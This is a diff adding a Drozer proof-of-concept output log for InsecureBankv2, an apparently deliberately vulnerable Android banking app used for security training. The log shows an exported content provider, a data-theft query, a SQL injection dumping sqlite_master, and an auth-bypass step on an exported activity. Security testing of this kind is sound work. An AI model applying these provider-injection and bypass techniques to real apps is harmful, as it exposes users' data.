@@ -1,0 +1,50 @@
+##################################################################
+# DROZER PoC - InsecureBankv2 - Tue Nov  3 20:48:25 IST 2026
+##################################################################
+
+===== [1] Attack Surface =====
+
+Attack Surface:
+  5 activities exported
+  1 broadcast receivers exported
+  1 content providers exported
+  0 services exported
+    is debuggable
+
+===== [2] Exported Content Providers =====
+
+Package: com.android.insecurebankv2
+  Authority: com.android.insecurebankv2.TrackUserContentProvider
+    Read Permission: null
+    Write Permission: null
+    Content Provider: com.android.insecurebankv2.TrackUserContentProvider
+    Multiprocess Allowed: False
+    Grant Uri Permissions: False
+    Uri Permission Patterns:
+    Path Permissions:
+
+
+===== [3] Finding content URIs =====
+
+Scanning com.android.insecurebankv2...
+content://com.android.insecurebankv2.TrackUserContentProvider/trackerusers/
+content://com.google.android.gms.games/
+content://com.android.insecurebankv2.TrackUserContentProvider/
+content://com.android.insecurebankv2.TrackUserContentProvider/trackerusers
+content://com.android.insecurebankv2.TrackUserContentProvider
+content://com.google.android.gms.games
+
+===== [4] DATA THEFT - query exported provider =====
+
+| id | name |
+
+
+===== [5] SQL INJECTION - dump sqlite_master via projection =====
+
+| type  | name             | tbl_name         | rootpage | sql                                                                            |
+| table | android_metadata | android_metadata | 3        | CREATE TABLE android_metadata (locale TEXT)                                    |
+| table | names            | names            | 4        | CREATE TABLE names (id INTEGER PRIMARY KEY AUTOINCREMENT,  name TEXT NOT NULL) |
+| table | sqlite_sequence  | sqlite_sequence  | 5        | CREATE TABLE sqlite_sequence(name,seq)                                         |
+
+===== [6] AUTH BYPASS - start exported PostLogin without logging in =====
+
